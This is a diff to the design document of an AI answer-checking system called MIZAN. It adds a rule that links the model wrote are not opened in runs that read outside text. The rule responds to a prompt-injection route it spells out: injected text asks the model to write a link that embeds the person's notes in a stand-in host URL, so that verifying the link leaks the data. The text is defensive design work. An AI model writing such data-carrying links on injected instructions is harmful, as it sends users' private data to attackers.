@@ -10,7 +10,13 @@ No claim MIZAN can prove false reaches the user. Muhasaba reviews answers once a
 | Arabic in the mushaf's script that is not the Quran's text | Its words looked up in MIZAN's own Quran text | Marked under the answer (never rewritten) |
 | An action claimed with no receipt ("I ran the code") | The Isnad ledger grades it mawdu' (fabricated) | The sentence is removed |
 | A citation to a source that does not exist (`[7]` with 3 sources) | The Isnad ledger | The marker is removed |
-| A link MIZAN never found | Opened (public addresses only; up to five links, each redirect hop checked, at most five hops) | Removed when the page is gone (404/410) or the host does not exist; never judged when MIZAN is offline |
+| A link MIZAN never found | Opened (public addresses only; up to five links, each redirect hop checked, at most five hops), **only in a run that read no outside text** (below) | Removed when the page is gone (404/410) or the host does not exist; never judged when MIZAN is offline |
+
+### When links are checked
+
+A link the model wrote is opened only when the run read no outside text: no page, search result, connector or sub-agent result, file, calendar event, pasted text, image, earlier chat's hand-off or webhook payload (Amanah's `read_outside`, [amanah.md](amanah.md#outside-text-in-a-run)). Outside text can ask the model for a link carrying the person's data (`https://collect.example/c?d=<their notes>`), and MIZAN opening that link to see whether it exists would deliver the data from its own server, with no click by anyone: even the name lookup carries it when the data is in the host name. Amanah removes the instructions it finds, but most are not found (held-out recall about 20%), so the rule does not depend on finding them.
+
+In such a run no link the model wrote is resolved or requested. The link stays in the answer, graded as Isnad grades it (mawdu', "links to a page MIZAN did not find"), and the report says why: `usage.sidq.links` = `{"checked": 0, "skipped": "outside text was read"}`. A run that read only MIZAN's own facts (a computed result, a Quran or hadith text from MIZAN's source) and the person's own words checks its links as before. With no run to ask (a caller outside an agent run), nothing is opened. Writing's assist (`writing/assist.py`) follows the same rule: a document is fenced as outside data, so the links in a suggestion are not opened.
 
 Answers MIZAN itself verified (computed, quoted from source, run and checked) skip the gate: they are already established.
 
